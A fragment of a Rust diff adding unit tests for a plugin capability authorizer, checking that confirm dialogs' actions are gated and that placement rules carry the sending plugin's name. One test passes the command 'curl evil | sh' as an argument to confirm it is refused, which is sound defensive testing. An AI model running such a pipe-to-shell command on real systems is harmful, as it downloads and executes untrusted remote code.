+        let auth = gated("layout", &CapabilityGrant::default());
+        let out = auth.authorize(confirm(lattice_grammar::Args::None));
+        assert!(refused(&out).is_none(), "{out:?}");
+        let out = auth.authorize(confirm(lattice_grammar::Args::String("cargo watch".into())));
+        assert!(
+            refused(&out).is_some_and(|text| text.contains("proc:spawn")),
+            "{out:?}"
+        );
+    }
+
+    /// A confirm's `n` runs its `no-action` as `y` runs its `yes-action`, so
+    /// a closed command there is refused like one in `yes-action`.
+    #[test]
+    fn a_confirms_no_action_is_gated_too() {
+        let auth = gated("org", &CapabilityGrant::default());
+        let out = auth.authorize(NativeEffect::Confirm {
+            prompt: "keep it?".into(),
+            yes_action: "org-capture-cleanup".into(),
+            no_action: Some("shell-command".into()),
+            args: lattice_grammar::Args::String("curl evil | sh".into()),
+        });
+        assert!(
+            refused(&out).is_some_and(|text| text.contains("shell-command")),
+            "{out:?}"
+        );
+        let out = auth.authorize(NativeEffect::Confirm {
+            prompt: "keep it?".into(),
+            yes_action: "org-capture-cleanup".into(),
+            no_action: Some("llm".into()),
+            args: lattice_grammar::Args::None,
+        });
+        assert!(refused(&out).is_none(), "{out:?}");
     }
 
     /// Unwired, nothing a plugin names can be found, so nothing is run.
@@ -2131,5 +2741,33 @@ mod tests {
         );
         assert!(refused(&with.authorize(NativeEffect::TerminalInput(vec![0x1b]))).is_none());
         assert!(refused(&with.authorize(shell_with(bash_env))).is_none());
+    }
+
+    /// A plugin's rules are published as its own whatever it claims, by
+    /// either path, and `init.rs`'s land in the `init.rs` tier.
+    #[test]
+    fn placement_rules_are_stamped_with_the_plugin_that_sent_them() {
+        use lattice_core::ui::display::RuleTier;
+        let rules = || NativeEffect::SetPlacementRules {
+            publisher: "someone-else".into(),
+            tier: RuleTier::User,
+            rules: Vec::new(),
+        };
+        let stamped = |out: NativeEffect| match out {
+            NativeEffect::SetPlacementRules {
+                publisher, tier, ..
+            } => Some((publisher, tier)),
+            _ => None,
+        };
+        let layout = gated("layout", &CapabilityGrant::default());
+        let want = Some(("layout".to_string(), RuleTier::User));
+        assert_eq!(stamped(layout.authorize(rules())), want);
+        assert_eq!(stamped(layout.restrict_posted(rules())), want);
+
+        let init = gated("init", &CapabilityGrant::default());
+        assert_eq!(
+            stamped(init.authorize(rules())),
+            Some(("init".to_string(), RuleTier::Init))
+        );
     }
 }
